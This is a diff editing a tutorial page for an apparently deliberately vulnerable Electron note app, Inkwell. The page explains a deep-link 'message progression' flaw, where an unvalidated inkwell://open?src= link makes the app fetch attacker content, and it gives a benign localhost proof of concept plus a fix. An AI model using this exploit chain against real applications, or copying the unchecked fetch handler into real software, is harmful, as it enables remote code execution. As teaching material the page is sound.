@@ -1,7 +1,7 @@
 # V6. Deep-link message progression
 
 !!! abstract "What you'll learn"
-    - How a custom URI scheme turns a link into app input
+    - How a custom URL scheme turns a link into app input
     - What a "message progression" vulnerability is
     - Why validating the entry point matters more than any single hop
 
@@ -10,21 +10,34 @@ to Boom / Paperlib).
 
 ## Vulnerable code
 
-Like `obsidian://` or `zotero://`, Inkwell registers a custom scheme so a note can
-be shared by link. Clicking `inkwell://open?src=<url>` opens the app and imports
-the note hosted at `<url>`:
+Many apps register a custom URL scheme — `obsidian://`, `zotero://`, `slack://`.
+Clicking such a link opens the app and tells it to do something. Inkwell registers
+`inkwell://` so a note can be shared by link: clicking
+`inkwell://open?src=<url>` imports the note hosted at `<url>`.
 
-```js title="src/main/deep-link.js"
---8<-- "src/main/deep-link.js"
+Here is the handler that runs when such a link opens:
+
+```js title="src/main/deep-link.js (the deep-link handler)"
+--8<-- "src/main/deep-link.js:v6-handler"
 ```
 
-`handleDeepLink` fetches whatever `src` points at — with no check on the host — and
-sends the fetched content to the renderer, which renders it ([V1](01-unsanitised-html.md)).
+Read it line by line:
+
+1. `const win = BrowserWindow.getAllWindows()[0];` — grab the app window.
+2. `const src = new URL(uri).searchParams.get('src');` — pull the `src` query
+   parameter out of the link. For our link that's the attacker's URL.
+3. `const content = await fetchUrl(src);` — **download whatever that URL points at.**
+   There is no check on which host `src` names.
+4. `win.webContents.send('import-note', content);` — hand the downloaded text to the
+   renderer, which renders it as a note ([V1](01-unsanitised-html.md)).
+
+So a single link makes the app fetch attacker-controlled content and render it.
 
 ## Exploit (benign PoC)
 
-This is the full chain **V6 → V1 → V3 → V4**. Host a malicious note on a local
-server (see [`exploits/v6-deep-link-mpv.md`](https://github.com/Dan1e1B/Inkwell/blob/main/exploits/v6-deep-link-mpv.md)):
+This is the full chain **V6 → V1 → V3 → V4**. First, host a malicious note on a
+local server (from
+[`exploits/v6-deep-link-mpv.md`](https://github.com/Dan1e1B/Inkwell/blob/main/exploits/v6-deep-link-mpv.md)):
 
 ```bash
 mkdir -p /tmp/attacker && cat > /tmp/attacker/evil-note.md <<'NOTE'
@@ -35,19 +48,26 @@ NOTE
 python3 -m http.server 8777 --directory /tmp/attacker
 ```
 
-Then launch Inkwell with the link (the same code path a real browser click uses):
+Then open the deep link (this runs the exact code path a real browser click would):
 
 ```bash
 npm start -- "inkwell://open?src=http://localhost:8777/evil-note.md"
 ```
 
-The attacker server logs the fetch, the note imports and opens, and
-`/tmp/inkwell-mpv-proof.txt` appears after the save dialog.
+What happens, hop by hop:
+
+- the attacker server logs a request → the **main process** fetched the URL (step 3);
+- an "Imported note" appears and opens → the **renderer** rendered the content;
+- confirm the save dialog, then check the marker file:
+
+```bash
+ls -l /tmp/inkwell-mpv-proof.txt
+```
 
 ## Why it works
 
-The danger is not any single line but the **progression**: attacker-controlled data
-crosses three process boundaries, each hop reusing a legitimate feature.
+The danger isn't any single line — it's the **progression**. Attacker data crosses
+three process boundaries, each hop reusing a legitimate feature:
 
 ```mermaid
 flowchart LR
@@ -57,13 +77,13 @@ flowchart LR
     D --> E[Main process<br/>exec V4 = RCE]
 ```
 
-external → main (fetch) → renderer (render) → main (sink). This is precisely the
-shape of Buzz to Boom's Paperlib zero-day in the PIC: a `paperlib://` link handled
-in the main process, forwarded unparsed, ending in command execution.
+external → main (fetch) → renderer (render) → main (sink). This is exactly the shape
+of Buzz to Boom's Paperlib zero-day in the PIC: a `paperlib://` link handled in the
+main process, forwarded unparsed, ending in command execution.
 
 ## Fix
 
-Break the progression at the entry point. Do not fetch arbitrary hosts, and do not
+Break the progression at the entry point. Don't fetch arbitrary hosts, and don't
 treat fetched content as trusted:
 
 ```diff
@@ -75,8 +95,8 @@ treat fetched content as trusted:
 + win.webContents.send('import-note', sanitize(content)); // still untrusted
 ```
 
-Better still, drop remote fetch entirely and import only from a local file the user
-explicitly picked through a dialog. Fixing V6 breaks the chain before it ever
+Better still, drop the remote fetch entirely and import only from a local file the
+user explicitly picked through a dialog. Fixing V6 breaks the chain before it ever
 reaches the renderer — even with V1/V3/V4 unchanged.
 
 ## How detection tools see it
